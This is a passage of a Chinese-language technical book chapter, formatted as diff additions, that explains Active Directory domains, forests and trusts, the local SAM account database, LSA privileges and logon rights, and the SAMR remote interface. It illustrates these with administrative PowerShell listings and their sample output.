+域成员可以通过组策略（Group Policy）应用集中管理的用户和计算机配置。GPO 的组策略容器（GPC）存储在 Active Directory 中，组策略模板（GPT）则存储在 SYSVOL 中；两部分分别通过目录复制和 SYSVOL 复制机制在域控制器之间同步。客户端根据作用域、安全筛选和策略处理规则，获取并应用适用的设置。
+
+域成员计算机还拥有自己的计算机账户。计算机可以使用该身份与域服务建立安全通道、执行计算机级身份验证，并在没有交互式用户登录时处理适用的计算机策略。
+
+从 Windows 2000 开始，AD 域使用 DNS 域名，例如图 10-2 中的 *mineral.local*。为了兼容传统 Windows 名称格式及应用程序，每个域还具有 NetBIOS 域名，例如 *MINERAL*。这两个名称可以分别用于不同的名称表示方式，部署时需要考虑名称冲突及兼容性。
+
+加入 AD 域并不会取消域成员计算机自身的本地账户命名空间。只要账户状态和登录策略允许，用户仍可以使用目标计算机的本地账户进行身份验证。本地账户也可以用于访问该计算机所提供的远程服务，但其身份不会因为计算机加入域而自动成为域账户，也不会自动获得其他计算机上资源的访问权限。
+
+域用户在成员计算机上获得的本地权限，还取决于该计算机的本地组成员关系和策略配置。例如，域用户或域组被加入某台计算机的本地 *Administrators* 组后，该用户在该计算机上可以获得相应的本地管理员身份。但这项本地组授权不会自动扩展到其他计算机：用户在一台计算机上属于本地 Administrators，并不意味着他们在网络中的另一台计算机上也具有管理员权限。
+
+#### 域林
+
+再进一步看，多个相关的 AD 域可以组成一个*林（Forest）*。林是 AD 的顶层逻辑边界，林中的域共享架构、配置和全局编录等目录服务基础，但每个域仍维护自己的域对象和域级管理边界。图 10-3 展示了一个包含三个域的林：*mineral.local* 是林根域，*engineering.mineral.local* 和 *sales.mineral.local* 是其子域。每个域都有自己的域目录分区和域控制器；用户、计算机及组等对象属于相应的域。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure10-3.webp)
+
+图10-3：域林
+
+林中的重要机制之一是信任关系（Trust Relationship）。信任允许一方在满足信任方向、范围及认证规则的条件下，接受另一方域中主体的身份验证结果。信任具有方向性：单向信任只允许一个方向上的认证信任，双向信任则允许双方相互接受对方的身份验证。图 10-3 中，林根域与两个子域之间均存在双向信任。创建子域时，父域与子域之间会建立默认的双向、可传递信任。这为跨域身份验证提供了路径，但不会自动授予用户访问另一域资源的权限；目标资源仍需执行自己的授权检查。
+
+因此，*engineering.mineral.local* 与 *sales.mineral.local* 通常不需要再建立一条直接信任，就可以通过共同的父域及林内可传递信任形成跨域认证路径。一个域中的用户可以在信任路径和协议条件允许时向另一域的服务进行身份验证，但能否访问目标资源仍由目标域中的组关系、资源 ACL 和其他授权规则决定。第 14 章将介绍 Kerberos 如何沿信任路径使用跨域票据。
+
+林还提供全局编录（Global Catalog，GC）。启用 GC 的域控制器保存其所在域的完整目录数据，并保存林中其他域对象的部分属性集合。客户端因此可以通过 GC 执行林范围的对象搜索，而不必逐个连接每个域查询。GC 是由域控制器承载的目录服务视图和查询能力，并不是独立于 AD 域控制器的另一套中央数据库。
+
+不同的 AD 林也可以通过信任关系建立跨林认证路径，如图 10-4 所示。建立信任不会合并两个林的目录、架构或账户数据库；双方仍保留各自的目录管理边界。管理员可以在两个林之间建立林信任，也可以在特定域之间建立外部信任，并根据需要配置单向或双向关系。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure10-4.webp)
+
+图10-4：具有信任关系的多个林
+
+需要区分林信任和外部信任。林信任建立在两个林之间，并可在这两个林各自的域之间提供可传递的认证路径；但它不会自动把信任扩展到与其中一方建立信任的第三个林。外部信任则通常连接两个指定域，属于非传递信任。因此，图 10-4 中 *vegetable.local* 与 *mineral.local* 之间的信任，并不意味着 *vegetable.local* 会自动信任与 *mineral.local* 存在其他信任关系的所有林。
+
+> 注意
+>
+> *管理信任关系可能很复杂，尤其是当域和林的数量增长时。可能会无意中创建信任关系，恶意用户可利用这些关系来危害企业网络。我不会讨论如何分析这些关系以发现安全问题；但是，安全工具BloodHound (*https://github.com/SpecterOps/BloodHound*) 可以帮助解决此问题。*
+
+接下来的章节将重点介绍本地账户环境和较简单的 AD 林配置。更复杂的多林信任设计涉及信任方向、传递范围和名称后缀路由等问题，可进一步参考 Microsoft 的技术文档。下面回到本机安全体系，了解 Windows 如何存储本地身份验证所需的账户信息和安全配置。
+
+### 本地域配置
+
+在 Windows 为登录会话创建相应的访问令牌之前，系统必须先验证登录主体的身份。用户需要提供适用于当前登录方式的凭据，例如用户名和密码、智能卡凭据，或由 Windows Hello 等组件处理的生物识别凭据。不同凭据类型的验证过程并不相同，但其结果都用于建立后续安全上下文。
+
+Windows 必须安全地维护账户信息、凭据验证材料和本地安全策略，但这些数据并不是以用户原始密码的形式统一保存。本地安全机构（Local Security Authority，LSA）负责协调多项本地安全功能，其用户态服务主要由 LSASS 进程承载，并与身份验证包、SAM 及其他安全组件协作。图 10-5 概述了本地账户信息与 LSA 安全策略的存储关系。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure10-5.webp)
+
+图10-5：本地域配置数据库
+
+Windows 为本地账户管理和 LSA 安全策略管理提供相应接口，PowerShell 等应用可以利用这些接口查询或修改获准访问的数据。账户数据库与 LSA 策略数据库承担不同职责：前者提供本地账户及组信息，后者管理本地安全策略及相关对象。不能因为两类接口都由安全子系统提供，就将它们视为同一数据库。
+
+#### 用户数据库
+
+本地 SAM 数据库主要维护本地用户和本地组的信息。用户记录包括账户名称、SID、账户控制属性及用于密码验证的材料；组记录则包括组名称、SID 和成员关系。这里保存的是身份管理和认证所需的数据，并不是用户可直接读取的明文密码。下面分别介绍如何查询这些账户信息。
+
+##### 检查本地用户账户
+
+您可以使用PowerShell内置的Get-LocalUser命令检查本地用户账户（代码清单 10-1）。
+
+
+```
+PS> Get-LocalUser | Select-Object Name, Enabled, Sid
+Name               Enabled SID
+----               ------- ---
+admin              True    S-1-5-21-2318445812-3516008893-216915059-1001
+Administrator      False   S-1-5-21-2318445812-3516008893-216915059-500
+DefaultAccount     False   S-1-5-21-2318445812-3516008893-216915059-503
+Guest              False   S-1-5-21-2318445812-3516008893-216915059-501
+user               True    S-1-5-21-2318445812-3516008893-216915059-1002
+WDAGUtilityAccount False   S-1-5-21-2318445812-3516008893-216915059-504
+```
+
+
+*代码清单 10-1：使用Get-LocalUser命令显示本地用户账户*
+
+该命令列出本机的本地用户账户，并显示账户名称、SID 及启用状态。若账户被禁用，使用该账户进行新的登录身份验证通常会失败，即使提交的密码正确也不例外。账户是否启用只是登录判断的一项条件；实际登录还可能受到登录权利、账户限制和其他安全策略约束。
+
+这些本地账户 SID 具有相同的前缀，末尾的相对标识符（Relative Identifier，RID）各不相同。共同前缀通常称为本机账户域 SID 或机器 SID；本地用户和本地组的 SID 由这一前缀与各自 RID 组合而成。Windows 在安装或系统准备过程中生成该 SID，但不应将“每台机器必然唯一”视为无条件保证：不正确地克隆或复制系统映像可能造成 SID 冲突。可以使用 `Get-NtSid` 并指定本机名称查询该 SID，如代码清单 10-2 所示。
+
+
+```
+PS> Get-NtSid -Name $env:COMPUTERNAME
+Name      Sid
+----      ---
+GRAPHITE\ S-1-5-21-2318445812-3516008893-216915059
+```
+
+
+*代码清单 10-2：查询机器SID*
+
+Windows 不提供用于读取本地用户明文密码的常规 API。对于传统 NT 密码验证，SAM 中保存的是密码派生的验证材料，其中包括通常所说的 *NT 哈希*。NT 哈希由密码的 UTF-16LE 表示经过 MD4 运算得到；它不是加密后的明文密码，也不能通过反向计算直接还原原始密码。
+
+本地交互式登录时，LSA 的相应身份验证包会使用用户提交的凭据执行验证，并与 SAM 中保存的验证材料进行比较。验证成功后，身份验证包返回建立登录会话所需的身份信息。这里不应简化为“LSA 直接读取哈希并进行一次比较”，因为实际过程由 LSA 与身份验证包协作完成。
+
+NT 哈希采用的 MD4 算法已不符合现代密码存储的安全要求。NT 哈希一旦泄露，攻击者可以尝试离线猜测密码，也可能在支持 NTLM 的网络认证场景中将其作为认证材料使用，这类攻击通常称为*传递哈希（Pass-the-Hash）*。因此，NT 哈希本身应视为敏感凭据，而不是普通的账户标识信息。
+
+> 注意
+>
+> *早期 Windows 版本还可能保存 LAN Manager（LM）哈希。LM 哈希采用的算法和密码处理方式存在严重缺陷，例如密码长度受限，并且会先转换为大写形式再分段处理。Windows Vista 及更新版本默认不再生成 LM 哈希，但升级系统或旧环境中仍可能存在历史配置。LM 哈希比 NT 哈希更容易受到离线破解攻击。*
+
+您可以使用New-LocalUser命令创建新的本地用户，如代码清单 10-3所示。您需要为用户提供用户名和密码。您还需要以管理员身份运行此命令；否则，很容易在本地系统上获得额外特权。
+
+
+
+
+```
+❶ PS> $password = Read-Host -AsSecureString -Prompt "Password"
+Password: ********
+
+PS> $name = "Test"
+❷ PS> New-LocalUser -Name $name -Password $password -Description "Test User"
+Name Enabled Description
+---- ------- -----------
+Test True    Test User
+
+❸ PS> Get-NtSid -Name "$env:COMPUTERNAME\$name"
+Name          Sid
+----          ---
+GRAPHITE\Test S-1-5-21-2318445812-3516008893-216915059-1003
+```
+
+
+*代码清单 10-3：创建新的本地用户*
+
+要创建新的本地用户，首先我们必须获取用户的密码❶。此密码必须是安全字符串，因此我们将AsSecureString参数传递给Read-Host命令。然后我们使用New-LocalUser命令创建用户，向其传递用户名和安全密码❷。如果未返回错误，则创建成功。
+
+创建用户后，我们可以查询LSA为新用户分配的SID。为此，我们使用`Get-NtSid`命令，并传入用户的完整名称，包括本地计算机名❸。您会注意到，该SID由机器SID和递增的最终RID组成。在此例中，下一个RID是1003，但根据本地创建的其他用户或组，它可能是任何值。
+
+安全字符串
+
+PowerShell 的 `Read-Host -AsSecureString` 返回 .NET 的 `System.Security.SecureString` 对象，而不是普通字符串。它的设计目标是减少敏感文本在托管内存中以明文形式长期存在的机会。在 Windows 上，SecureString 会对其内部内容进行保护，并在调用者需要使用明文时通过受控接口访问内容。
+
+但 SecureString 不能保证密码在整个处理过程中始终安全。调用代码仍可能将其转换为普通字符串或复制到其他缓冲区；一旦解密或转换，明文就可能出现在托管或非托管内存中。它也无法防止进程内恶意代码、调试器或具有足够权限的攻击者读取进程内存。因此，应将 SecureString 理解为降低意外暴露风险的辅助类型，而不是可靠的密码保险箱。实际使用时，应尽量缩短明文凭据的生命周期，并在不再需要时释放相关对象和缓冲区。
+
+要从本地系统删除在代码清单 10-3中创建的用户，请使用`Remove-LocalUser`命令：
+
+```
+PS> Remove-LocalUser -Name $name
+```
+
+请注意，此命令仅删除账户；删除操作并不保证用户可能创建的任何资源都会被移除。因此，LSA不应重用RID：这可能会允许新用户访问先前已删除用户账户的资源。
+
+##### 检查本地组
+
+您可以通过使用`Get-LocalGroup`命令，以类似于检查用户的方式检查本地组（代码清单 10-4）。
+
+```
+PS> Get-LocalGroup | Select-Object Name, Sid
+Name                    SID
+----                    ---
+Awesome Users           S-1-5-21-2318445812-3516008893-216915059-1004
+Administrators          S-1-5-32-544
+Backup Operators        S-1-5-32-551
+Cryptographic Operators S-1-5-32-569
+--snip--
+```
+
+*代码清单 10-4：使用`Get-LocalGroup`命令显示本地组*
+
+您会注意到列表中有两种类型的SID。第一组*Awesome Users*的SID以机器SID为前缀。这是一个本地定义的组。其余组的SID具有不同的前缀。正如我们在第5章中所见，这是*BUILTIN*域的域SID。这些组，如*BUILTIN\Administrators*，是随用户数据库默认创建的。
+
+用户数据库中的每个本地组都有一个成员列表，成员可以是用户或其他组。我们可以使用`Get-LocalGroupMember`命令获取组成员列表，如代码清单 10-5所示。
+
+```
+PS> Get-LocalGroupMember -Name "Awesome Users"
+ObjectClass Name                     PrincipalSource
+----------- ----                     ---------------
+User        GRAPHITE\admin           Local
+Group       NT AUTHORITY\INTERACTIVE Unknown
+```
+
+*代码清单 10-5：显示* Awesome Users *组的本地组成员*
+
+代码清单 10-5为*Awesome Users*组的每个成员显示了三列。ObjectClass列表示条目的类型（在此例中为User或Group）。如果添加了一个组作为条目，则该组的所有成员也将是外层组的成员。因此，此输出表明*INTERACTIVE*组的所有成员也是*Awesome Users*组的成员。
+
+代码清单 10-6展示了如何使用`New-LocalGroup`和`Add-LocalGroupMember`命令添加新组和新组成员。您需要以管理员身份运行这些命令。
+
+```
+PS> $name = "TestGroup"
+❶ PS> New-LocalGroup -Name $name -Description "Test Group"
+Name      Description
+----      -----------
+TestGroup Test Group
+
+❷ PS> Get-NtSid -Name "$env:COMPUTERNAME\$name"
+Name               Sid
+----               ---
+GRAPHITE\TestGroup S-1-5-21-2318445812-3516008893-216915059-1005
+
+❸ PS> Add-LocalGroupMember -Name $name -Member "$env:USERDOMAIN\$env:USERNAME"
+PS> Get-LocalGroupMember -Name $name
+ObjectClass Name           PrincipalSource
+----------- ----           ---------------
+❹ User        GRAPHITE\admin Local
+```
+
+*代码清单 10-6：添加新的本地组和组成员*
+
+我们首先添加一个新的本地组，指定组的名称❶。与用户一样，我们可以使用`Get-NtSid`命令查询组的SID❷。
+
+要向组中添加新成员，我们使用`Add-LocalGroupMember`命令，指定组和要添加的成员❸。查询组成员身份显示用户已成功添加❹。请注意，将用户加入本地组不会修改该用户已经创建的访问令牌。现有进程和登录会话仍使用创建时的组成员信息；用户需要重新登录并建立新的登录会话，新的令牌才会反映更新后的组成员关系。
+
+要删除在代码清单 10-6中添加的本地组，请使用`Remove-LocalGroup`命令：
+
+
+```
+PS> Remove-LocalGroup -Name $name
+```
+
+
+关于用户数据库，我们就说到这里。接下来，让我们转向LSA维护的另一个数据库：策略数据库。
+
+#### LSA 策略数据库
+
+本地安全机构（Local Security Authority，LSA）还维护与本地安全策略相关的数据库，其中包括账户权利分配、系统审计策略以及供系统服务和凭据管理使用的机密对象（LSA Secret）。本节先讨论账户权利，后文介绍 LSA 策略数据库的访问机制。
+
+Windows 的用户权利分配（User Rights Assignment）包含两类不同的配置。**登录权利（Logon Right）**用于控制账户能否采用某种登录类型，例如交互式登录、网络登录或作为服务登录；**系统特权（Privilege）**则授予主体执行特定系统操作的资格，例如备份文件或更改系统时间。两者都由本地安全策略管理，并通过用户或组的 SID 分配，但它们并不是同一种权限，也不会以相同方式参与登录和访问检查。代码清单 10-7 使用 `Get-NtAccountRight` 查询特权分配。
+
+
+
+
+```
+PS> Get-NtAccountRight -Type Privilege
+Name                          Sids
+----                          ----
+SeCreateTokenPrivilege
+SeAssignPrimaryTokenPrivilege NT AUTHORITY\NETWORK SERVICE, ...
+SeLockMemoryPrivilege
+SeIncreaseQuotaPrivilege      BUILTIN\Administrators, ...
+SeMachineAccountPrivilege
+SeTcbPrivilege
+SeSecurityPrivilege           BUILTIN\Administrators
+SeTakeOwnershipPrivilege      BUILTIN\Administrators
+--snip--
+```
+
+
+*代码清单 10-7：显示本地系统的特权账户权限*
+
+本例通过 `-Type Privilege` 只枚举系统特权的分配情况。输出列出特权名称，以及获分配该特权的用户或组 SID。这里显示的是本地安全策略中的分配关系，不是当前系统中每个进程令牌实际包含的特权列表。调用者能够查询的策略信息还取决于其对本地安全策略的访问权限。
+
+输出中有些特权没有列出账户或组 SID。这不一定表示系统中不存在拥有该特权的主体；部分特权可能由系统在创建特定类型的令牌时直接赋予。例如，*SYSTEM* 令牌包含若干系统级特权，其来源不一定是本机用户权利分配列表中的显式条目。
+
+> 注意
+>
+> *向普通账户分配高权限特权可能使其获得远超普通用户的系统能力。例如，`SeTcbPrivilege`（Act as part of the operating system）允许主体代表操作系统执行特定安全操作，具有极高的信任级别。拥有某项特权并不意味着该账户在所有方面都与 Administrators 组等价；具体影响取决于特权本身以及系统如何使用它。第 12 章讨论令牌创建时，将进一步说明这类特权的安全影响。*
+
+使用相同的 `Get-NtAccountRight` 命令，并将 `-Type` 设置为 `Logon`，即可查看登录权利的分配情况。代码清单 10-8 展示了本机当前配置的登录权利。
+
+
+```
+PS> Get-NtAccountRight -Type Logon
+Name                              Sids
+----                              ----
+SeInteractiveLogonRight           BUILTIN\Backup Operators, BUILTIN\Users, ...
+SeNetworkLogonRight               BUILTIN\Backup Operators, BUILTIN\Users, ...
+SeBatchLogonRight                 BUILTIN\Administrators, ...
+SeServiceLogonRight               NT SERVICE\ALL SERVICES, ...
+SeRemoteInteractiveLogonRight     BUILTIN\Remote Desktop Users, ...
+SeDenyInteractiveLogonRight       GRAPHITE\Guest
+SeDenyNetworkLogonRight           GRAPHITE\Guest
+SeDenyBatchLogonRight
+SeDenyServiceLogonRight
+SeDenyRemoteInteractiveLogonRight
+```
+
+
+*代码清单 10-8：显示本地系统的登录账户权限*
+
+这些名称与系统特权一样以 `Se` 开头，但它们表示的是登录权利，而不是访问令牌中的 `TokenPrivileges`。登录权利决定主体能否建立特定类型的登录会话。常见登录类型具有对应的允许和拒绝权利，见表 10-1。
+
+| 允许权限                     | 拒绝权限                          | 描述                                                         |
+| :--------------------------- | :-------------------------------- | :----------------------------------------------------------- |
+| SeInteractiveLogonRight      | SeDenyInteractiveLogonRight       | 进行交互式会话的身份验证。                                   |
+| SeNetworkLogonRight          | SeDenyNetworkLogonRight           | 从网络进行身份验证。                                         |
+| SeBatchLogonRight            | SeDenyBatchLogonRight             | 在没有交互式控制台会话的情况下对本地系统进行身份验证。       |
+| SeServiceLogonRight          | SeDenyServiceLogonRight           | 对服务进程进行身份验证。                                     |
+| SeRemoteInteractiveLogonRight | SeDenyRemoteInteractiveLogonRight | 进行身份验证以与远程桌面交互。                               |
+
+对于受登录权利约束的登录类型，系统会综合检查账户 SID 及其组成员关系对应的允许和拒绝分配。凭据正确并不保证登录成功：如果主体不具备相应的允许权利，或命中对应的拒绝权利，登录仍可能失败。例如，交互式登录受 `SeInteractiveLogonRight` 及其拒绝项约束；网络登录则使用 `SeNetworkLogonRight` 及其拒绝项。拒绝登录权利优先于相应的允许权利。即使网络登录成功，访问文件共享仍需通过共享权限和文件系统 DACL 等资源授权检查。
+
+NtObjectManager 还提供了修改用户权利分配的命令。可以使用 `Add-NtAccountRight` 将用户或组 SID 添加到指定权利的分配列表中，并使用 `Remove-NtAccountRight` 删除相应 SID。修改这些设置会影响后续适用的登录或令牌创建过程；它不会自动重写已经存在的访问令牌。第 12 章将进一步展示这些命令的使用方式。
+
+##### 补充原理：账户信息、登录权利与资源权限的来源
+
+Windows 并不存在一张能够完整列出用户所有有效权限的“账户权限表”。账户数据库维护主体身份和组成员关系；本机安全策略保存登录权利和特权分配；登录过程据此构造访问令牌；资源安全描述符则在实际访问时参与授权检查。这些信息由不同组件维护，并在不同阶段发挥作用。
+
+![账户信息、安全策略与令牌构造的关系](./image/diagrams/account-policy-token-authorization.svg)
+
+*补充示意图：身份数据与本机安全策略在登录及令牌构造过程中汇合；资源的安全描述符和访问掩码在实际访问时另行参与授权。图为逻辑关系，不代表固定的内部调用顺序。*
+
+| 层次 | 主要内容 | 解决的问题 |
+| --- | --- | --- |
+| 本机 SAM 或 AD DS | 账户身份、SID、组关系、认证所需的验证材料 | 主体身份从何处确认 |
+| 本机 LSA Policy | 登录权利、系统特权分配及其他本地安全策略 | 主体可采用何种登录类型、可获得哪些系统能力 |
+| Access Token | 当前安全上下文的用户、组、特权及其他属性 | 此次访问由谁代表、使用哪些有效安全属性 |
+| Security Descriptor | 所有者、DACL、SACL 及相关控制信息 | 资源自身采用哪些保护规则 |
+| Desired Access | 本次请求所需的访问掩码 | 本次访问具体需要哪些操作权限 |
+
+以域用户 Alice 为例，她的账户 SID 和域组成员关系由 Active Directory 维护。当 Alice 登录 FILE01 时，FILE01 仍需应用本机的登录权利和安全策略，并根据认证结果及本地组关系构造相应的访问令牌。即使 Alice 的域账户和组成员关系没有变化，FILE01 与 FILE02 仍可能配置不同的登录限制、本地特权分配和资源 ACL，因此她在两台计算机上的有效权限也可能不同。
+
+登录权利、特权及访问权限虽然都与“权限”有关，却具有不同的判断对象：
+
+- 登录权利用于判断是否允许相应登录操作。例如允许网络登录，不表示自动允许读取某个共享文件。
+- 系统特权用于规定特定系统操作的资格。策略中已分配某项特权，不表示当前每个令牌都包含并启用了该特权。
+- 对象访问权限描述对某个对象的具体操作，例如读取文件数据或修改注册表值。通常由访问令牌、资源的保护规则及本次访问要求共同决定。
+
+组策略更新用户权利分配后，新的策略会在相应的策略刷新和后续登录、令牌创建过程中体现。已经创建的访问令牌不会因为策略数据库发生变化就自动更新。排查用户无法执行某项操作的原因时，应分别检查策略中的权利分配、当前令牌的实际用户和组属性，以及目标对象的安全描述符，不能只根据账户所属组推断其当前权限。
+
+参考：[Account Rights Constants](https://learn.microsoft.com/en-us/windows/win32/secauthz/account-rights-constants)、[Privileges](https://learn.microsoft.com/en-us/windows/win32/secauthz/privileges)、[Assigning Privileges to an Account](https://learn.microsoft.com/en-us/windows/win32/secbp/assigning-privileges-to-an-account)、[Access Rights and Access Masks](https://learn.microsoft.com/en-us/windows/win32/secauthz/access-rights-and-access-masks)。
+
+### 远程 LSA 服务
+
+前面使用 `Get-LocalUser` 和 `Get-NtAccountRight` 等 PowerShell 命令查看本地账户和安全策略。这些命令通过 Windows 提供的管理接口访问相应服务，并不是直接解析 SAM 或 SECURITY 数据库文件。图 10-6 展示了应用程序如何通过系统接口访问 SAM 与 LSA 策略对象。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure10-6.webp)
+
+图 10-6：LSA 的远程服务和对象
+
+以 `Get-LocalUser` 为例，该命令通过 Windows 账户管理接口枚举本地用户。账户记录由安全账户管理器（Security Account Manager，SAM）维护；SAM 也提供基于远程协议的管理接口，允许经过授权的客户端连接服务器，并访问域、用户、组和别名等对象。客户端必须先取得服务器和相应对象的句柄，再根据句柄授予的访问权限执行具体操作。
+
+另一方面，本地 LSA 策略数据由系统的 SECURITY 注册表配置单元及相关安全机制维护。应用程序通过 LSA 策略 API 查询或修改获准访问的策略对象；远程管理则可以使用 Windows 定义的 LSA 远程协议访问受支持的策略信息。LSA 策略对象与 SAM 用户、组对象属于不同的管理模型。
+
+SAM 远程协议（SAMR）与 LSA 远程协议（LSARPC）管理不同类别的安全信息，但都采用基于句柄和访问权限的对象管理方式。一般过程包括：
+
+- 客户端先连接目标服务，并打开服务器或策略对象。
+- 在取得所需访问权限后，再打开域、用户、组或策略等具体对象。
+- 服务根据对象的安全描述符、句柄授予的访问权限及操作要求，判断客户端能否执行相应操作。
+
+因此，能够连接服务并不意味着可以执行所有管理操作；后续每个对象和操作仍受到各自访问权限的约束。
+
+高级 PowerShell 命令可以在本机调用相关接口，而支持远程访问的协议也可用于经过授权的远程管理。为了理解其对象模型和权限检查行为，后续章节将通过底层 API 解释如何访问相应的账户及策略对象。
+
+#### SAM 远程服务
+
+Microsoft 在 *[MS-SAMR] SAM Remote Protocol* 规范中描述了 SAM 的远程管理协议。应用程序通常不需要自行实现该协议，而是可以使用 Windows 提供的 `SamConnect` API 连接到 SAM 服务。调用成功后会返回服务器连接句柄，后续打开域、用户、组或别名对象的操作都通过相应句柄完成。
+
+在 代码清单 10-9 中，我们使用 `Connect-SamServer` 命令建立到 SAM 的连接，该命令封装了 `SamConnect` API。
+
+```
+PS> $server = Connect-SamServer -ServerName 'localhost'
+PS> Format-NtSecurityDescriptor $server -Summary -MapGeneric
+<Owner> : BUILTIN\Administrators
+<Group> : BUILTIN\Administrators
+<DACL>
+Everyone: (Allowed)(None)(Connect|EnumerateDomains|LookupDomain|ReadControl)
+BUILTIN\Administrators: (Allowed)(None)(Full Access)
+NAMED CAPABILITIES\User Signin Support: (Allowed)(None)(GenericExecute|GenericRead)
+```
+
+
+*代码清单 10-9：连接到 SAM 并显示其安全描述符*
+
+可以通过 `-ServerName` 指定提供 SAM 服务的计算机。本例使用 *localhost* 连接本机；由于本机是该命令的默认目标，因此显式指定它只是为了让示例更清楚。连接对象本身也具有安全描述符，可以使用第 5 章介绍的 `Format-NtSecurityDescriptor` 查看其访问控制规则。
+
+> 注意
+>
+> *在 第 6 章 中，我们讨论了使用 `Set-NtSecurityDescriptor` 命令修改安全描述符。您可以使用它来授予其他用户对 SAM 的访问权限，但不建议这样做；如果操作不当，可能会授予低权限用户 SAM 访问权限，从而导致权限提升，甚至远程入侵 Windows 系统。*
+
+可以使用 `-Access` 指定连接 SAM 服务器时请求的访问权限。如果未指定，示例命令会请求由安全描述符允许的最大访问权限（`MAXIMUM_ALLOWED`）。SAM 服务器连接对象定义了以下访问权：
+
+Connect  允许连接到 SAM 服务器
+
+Shutdown  允许关闭 SAM 服务器
+
+Initialize  允许初始化 SAM 数据库
+
+CreateDomain  允许在 SAM 数据库中创建新域
+
+EnumerateDomains  允许枚举 SAM 数据库中的域
+
+LookupDomain  允许从 SAM 数据库中查找域信息
+
+建立 SAM 服务器连接至少需要获得 `Connect` 访问权。`Shutdown`、`Initialize` 和 `CreateDomain` 虽然仍出现在访问权定义中，但对应操作在现代 Windows SAM 服务中并非可供普通客户端使用的常规管理功能。不能仅因为这些访问权名称仍存在，就认为调用者可以实际执行相应操作。
+
+> 注意
+>
+> *Windows 对远程 SAM 管理实施了额外限制。即使 SAM 服务器对象的安全描述符授予了相应权限，远程调用者仍可能受到系统版本、安全策略和远程 SAM 限制机制的约束。因而，不能仅凭安全描述符就断定远程客户端一定能够枚举本地账户。域控制器上的 SAMR 行为与成员计算机的本地 SAM 管理也有所不同。*
+
+##### 域对象
+
+*域对象* 是 SAM 暴露的可安全资源。连接上的 EnumerateDomains 访问权限允许您枚举 SAM 数据库中的域名，而 LookupDomain 则允许您将这些名称转换为 SID，这是使用 SamOpenDomain API 打开域对象所必需的。
+
+PowerShell 在 Get-SamDomain 命令中实现了此 API。在 代码清单 10-10 中，我们使用它来检查 SAM 数据库中的域配置。
+
+
+```
+PS> Get-SamDomain -Server $server -InfoOnly
+Name     DomainId
+----     --------
+GRAPHITE S-1-5-21-2318445812-3516008893-216915059
+Builtin  S-1-5-32
+
+PS> $domain = Get-SamDomain -Server $server -Name "$env:COMPUTERNAME"
+PS> $domain.PasswordInformation
+MinimumLength : 7
+HistoryLength : 24
+Properties    : Complex
+MaximumAge    : 42.00:00:00
+MinimumAge    : 1.00:00:00
+```
+
+
+*代码清单 10-10：枚举并打开域*
+
+首先枚举 SAM 服务公开的域对象。指定 `-InfoOnly` 时，命令只返回域名称和 SID 等基本信息，不会为每个域打开可供后续操作的对象句柄。本例连接的是工作站，因此列出两个域：本地账户域 *GRAPHITE*，其 SID 为本机账户域 SID；以及内置域 *Builtin*，其中包含 *BUILTIN\Administrators* 等内置别名。
+
+如果连接的是域控制器，情况则不同。域控制器不维护成员计算机那样的本地用户账户数据库；SAMR 服务会将域账户管理请求映射到 Active Directory 中的域对象。因此，在域控制器上不能像在成员计算机上那样查询一套独立的本地用户账户。第 11 章将介绍如何通过 Active Directory 的原生目录协议访问域目录信息。
+
+也可以使用域名称或 SID 打开相应的 SAM 域对象。本例通过名称打开本地账户域。域对象本身是可安全保护的对象，打开时需要请求相应的访问权。常见访问权包括：
+
+ReadPasswordParameters  允许读取密码参数（如策略）
+
+WritePasswordParams  允许写入密码参数
+
+ReadOtherParameters  允许读取一般域信息
+
+WriteOtherParameters  允许写入一般域信息
+
+CreateUser  允许创建新用户
+
+CreateGroup  允许创建新组
+
+CreateAlias  允许创建新别名
+
+GetAliasMembership  允许获取别名的成员资格
+
+ListAccounts  允许枚举域中的用户、组或别名
+
+Lookup  允许查找用户、组或别名的名称或 ID
+
+AdministerServer  允许更改域配置，如域复制
+
+拥有适当的访问权限后，您可以读取或写入域对象的属性。例如，如果您获得了 ReadPasswordParameters 访问权限，您可以使用 PasswordInformation 属性查询域的密码策略，如我们在 代码清单 10-10 中所做的那样。
+
+获得 `ListAccounts` 访问权后，还可以通过域对象枚举该域中的三类 SAMR 对象：用户（User）、组（Group）和别名（Alias）。它们分别代表不同的账户和成员关系模型，下面逐一介绍。
+
+##### 用户对象
+
+SAMR 的*用户对象（User Object）*代表一个账户记录。在本例中，域对象是本机 SAM 的本地账户域，因此这些用户对象对应本地用户账户。可以使用 `SamOpenUser` API 或 NtObjectManager 的 `Get-SamUser` 命令打开用户对象。代码清单 10-11 展示如何枚举并查询本地账户。
+
+
+
+
+```
+PS> Get-SamUser -Domain $domain -InfoOnly
+Name               Sid
+----               ---
+admin              S-1-5-21-2318445812-3516008893-216915059-1001
+Administrator      S-1-5-21-2318445812-3516008893-216915059-500
+DefaultAccount     S-1-5-21-2318445812-3516008893-216915059-503
+Guest              S-1-5-21-2318445812-3516008893-216915059-501
+user               S-1-5-21-2318445812-3516008893-216915059-1002
+WDAGUtilityAccount S-1-5-21-2318445812-3516008893-216915059-504
+
+❶ PS> $user = Get-SamUser -Domain $domain -Name "WDAGUtilityAccount"
+PS> $user.UserAccountControl
+❷ AccountDisabled, NormalAccount
+PS> Format-NtSecurityDescriptor $user -Summary
+<Owner> : BUILTIN\Administrators
+<Group> : BUILTIN\Administrators
+<DACL>
+❸ Everyone: (Allowed)(None)(ReadGeneral|ReadPreferences|ReadLogon|ReadAccount|
+ChangePassword|ListGroups|ReadGroupInformation|ReadControl)
+❹ BUILTIN\Administrators: (Allowed)(None)(Full Access)
+GRAPHITE\WDAGUtilityAccount: (Allowed)(None)(WritePreferences|ChangePassword|
+ReadControl)
+```
+
+
+*代码清单 10-11：枚举域中的用户*
+
+这里返回的用户名和 SID 应与代码清单 10-1 中 `Get-LocalUser` 的结果对应。若要读取账户控制标志或安全描述符等详细信息，需要进一步打开具体的用户对象❶。
+
+打开用户对象后，可以查询其 `UserAccountControl` 标志。该字段包含多个描述账户状态和属性的标志，并非只表示账户是否启用。本例中的 *WDAGUtilityAccount* 带有 `AccountDisabled` 标志❷，与代码清单 10-1 中 `Enabled` 为 `False` 的结果一致。
+
